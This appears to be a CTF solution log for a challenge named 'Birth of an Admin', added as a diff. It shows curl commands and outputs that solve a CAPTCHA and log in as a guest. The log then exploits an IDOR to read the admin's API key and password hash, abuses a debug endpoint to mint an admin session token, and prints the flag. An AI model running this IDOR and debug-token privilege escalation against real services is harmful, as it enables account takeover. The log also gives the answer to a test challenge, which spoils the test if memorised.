@@ -1,0 +1,224 @@
+================================================================================
+TERMINAL SESSION LOG - Birth of an Admin CTF
+================================================================================
+Challenge: http://challenge.tcshackquest.com:34912/
+Date: Sat, 05 Dec 2026
+================================================================================
+
+--- STEP 1: Fetch CAPTCHA Challenge ---
+Command:
+  CAPTCHA=$(curl -sS http://challenge.tcshackquest.com:34912/_discovery/captcha)
+  echo "$CAPTCHA" > captcha_raw.txt
+
+--- STEP 2: Parse CAPTCHA (First Attempt - Failed to Parse Hex Expression) ---
+Command:
+  cat > parse_captcha.py <<'PY'
+  import json
+  import re
+
+  data = open("captcha_raw.txt", encoding="utf-8").read()
+
+  fixed = []
+  inside = False
+  escaped = False
+
+  for ch in data:
+      if inside and ord(ch) < 32:
+          fixed.append(json.dumps(ch)[1:-1])
+          continue
+
+      fixed.append(ch)
+
+      if escaped:
+          escaped = False
+      elif ch == '\\' and inside:
+          escaped = True
+      elif ch == '"':
+          inside = not inside
+
+  obj = json.loads(''.join(fixed))
+
+  print("Challenge ID:", obj.get("challengeId"))
+
+  svg = obj.get("imageRaw", "")
+  texts = re.findall(r'<text[^>]*>(.*?)</text>', svg, re.S)
+
+  print("CAPTCHA text:", texts)
+
+  expr = ''.join(texts)
+  m = re.search(r'(\d+)\s*mod\s*(\d+)', expr)
+
+  if m:
+      a, b = map(int, m.groups())
+      print("Answer:", a % b)
+  else:
+      print("Could not identify CAPTCHA expression")
+  PY
+
+  python3 parse_captcha.py
+
+Output:
+  Challenge ID: d2b2ccc87f492d42420ac95fde99b792
+  CAPTCHA text: ['0', 'x', '4', '5', ' ', '+', ' ', '0', 'x', 'C', '8', ' ', '=', ' ', '?']
+  Could not identify CAPTCHA expression
+
+Note: The CAPTCHA was a hex addition (0x45 + 0xC8), not a modulo operation. The parser only looked for "mod" pattern.
+
+--- STEP 3: Manual CAPTCHA Solving (Hex Addition) ---
+Command:
+  python3 -c "print(hex(0x45 + 0xC8), 0x45 + 0xC8)"
+
+Output:
+  0x10d 269
+
+Command:
+  ANSWER=$(python3 - <<'PY'
+  print(0x45 + 0xC8)
+  PY
+  )
+  echo "ANSWER=$ANSWER"
+
+Output:
+  ANSWER=269
+
+--- STEP 4: Verify CAPTCHA & Get Discovery Token ---
+Command:
+  curl -i -X POST \
+  http://challenge.tcshackquest.com:34912/_discovery/captcha/verify \
+  -H "Content-Type: application/json" \
+  -d "{\"challengeId\":\"d2b2ccc87f492d42420ac95fde99b792\",\"answer\":$ANSWER}"
+
+Output:
+  HTTP/1.1 200 OK
+  Date: Sat, 05 Dec 2026 07:41:13 GMT
+  Content-Type: application/json
+  Content-Length: 104
+  Connection: keep-alive
+  Server: Werkzeug/3.1.9 Python/3.12.16
+
+  {"X-Discovery-Token":"3ab6a1a2a2774d356f2e91ee33175cd1ab5266d0c6041372","expiresIn":600,"success":true}
+
+--- STEP 5: Set Discovery Token & Login as Guest ---
+Command:
+  DISCOVERY_TOKEN="3ab6a1a2a2774d356f2e91ee33175cd1ab5266d0c6041372"
+
+  TOKEN=$(curl -s -X POST http://challenge.tcshackquest.com:34912/api/auth/login \
+  -H "Content-Type: application/json" \
+  -d '{"email":"ctfplayer@hq.com","password":"welcome123"}' |
+  python3 -c "import sys,json; print(json.load(sys.stdin)['token'])")
+
+  echo "Guest token: $TOKEN"
+
+Output:
+  Guest token: 892ce9ce49d0c1b64a3c60a4bd6274c531bd28b1c4b83971d153418fa5ead82d
+
+--- STEP 6: Exploit IDOR - Get Admin User Details (userId=1) ---
+Command:
+  curl -s -X POST http://challenge.tcshackquest.com:34912/api/rpc \
+  -H "Content-Type: application/json" \
+  -H "X-Discovery-Token: $DISCOVERY_TOKEN" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d '{"jsonrpc":"2.0","method":"admin.getUserDetails","params":{"userId":1},"id":1}' | python3 -m json.tool
+
+Output:
+  {
+      "id": 1,
+      "jsonrpc": "2.0",
+      "result": {
+          "apiKey": "hvn_adm_bd146ce5bce4bf529cebc886c6aaa3ef0d16ac84c653c68c",
+          "createdAt": "2024-01-15T08:00:00Z",
+          "department": "Platform Engineering",
+          "displayName": "Halvane Admin",
+          "email": "admin@halvane.example",
+          "id": 1,
+          "passwordHash": "7451a1cecdb56b4ca6f58a98df8e416f8ba65ce9e4ceb8c57303bb0d13f649a3",
+          "permissions": [
+              "read",
+              "write",
+              "admin",
+              "debug",
+              "internal"
+          ],
+          "role": "admin"
+      }
+  }
+
+--- STEP 7: Extract Admin API Key ---
+Command:
+  ADMIN_API_KEY="hvn_adm_bd146ce5bce4bf529cebc886c6aaa3ef0d16ac84c653c68c"
+
+--- STEP 8: Generate Admin Session Token via Debug Endpoint ---
+Command:
+  curl -s -X POST http://challenge.tcshackquest.com:34912/api/rpc \
+  -H "Content-Type: application/json" \
+  -H "X-Discovery-Token: $DISCOVERY_TOKEN" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d "{\"jsonrpc\":\"2.0\",\"method\":\"debug.getSessionToken\",\"params\":{\"apiKey\":\"$ADMIN_API_KEY\"},\"id\":1}" | python3 -m json.tool
+
+Output:
+  {
+      "id": 1,
+      "jsonrpc": "2.0",
+      "result": {
+          "_debug": "Token generated via debug endpoint",
+          "expiresIn": 3600,
+          "role": "admin",
+          "sessionToken": "ad341a2c078618eb51ddd055db7705a0d79cee3e4725e9dcc75073e601197328",
+          "userId": 1
+      }
+  }
+
+--- STEP 9: Extract Admin Token ---
+Command:
+  ADMIN_TOKEN=$(curl -s -X POST http://challenge.tcshackquest.com:34912/api/rpc \
+  -H "Content-Type: application/json" \
+  -H "X-Discovery-Token: $DISCOVERY_TOKEN" \
+  -H "Authorization: Bearer $TOKEN" \
+  -d "{\"jsonrpc\":\"2.0\",\"method\":\"debug.getSessionToken\",\"params\":{\"apiKey\":\"$ADMIN_API_KEY\"},\"id\":1}" |
+  python3 -c "import sys,json; print(json.load(sys.stdin)['result']['sessionToken'])")
+
+  echo "$ADMIN_TOKEN"
+
+Output:
+  d095a9f6f7d4028701767e441dbdb27e57dd9f566aaa241da80c7bed5ac34e19
+
+--- STEP 10: Retrieve Flag with Admin Token ---
+Command:
+  curl -s \
+  -H "Authorization: Bearer $ADMIN_TOKEN" \
+  http://challenge.tcshackquest.com:34912/secrets
+
+Output:
+  <!doctype html>
+  <html lang="en"><head><meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Unlocked · Birth of an Admin</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link rel="stylesheet" href="/css/game.css">
+  </head>
+  <body>
+    <header class="hud">
+      <div class="brand">
+        <div class="shield">🛡️</div>
+        <div class="title">Birth of an <span class="pp">Admin</span></div>
+      </div>
+      <div class="hud-right">
+        <a class="link-btn" href="/api/docs" target="_blank" rel="noopener">/api/docs ↗</a>
+      </div>
+    </header>
+    <main class="stage"><div class="wrap">
+      <div class="panel win">
+        <div class="glyph win">🏆</div>
+        <div class="headline win">Secret unlocked - admin access confirmed.</div>
+        <div class="loot">HQ11{843deb2ed12f01e864d7c5caedc9817d}</div>
+        <div class="actions">
+          <a class="btn gold" href="/">← back</a>
+        </div>
+      </div>
+    </div></main>
+  </body></html>
+
+================================================================================
+FLAG: HQ11{843deb2ed12f01e864d7c5caedc9817d}
+================================================================================
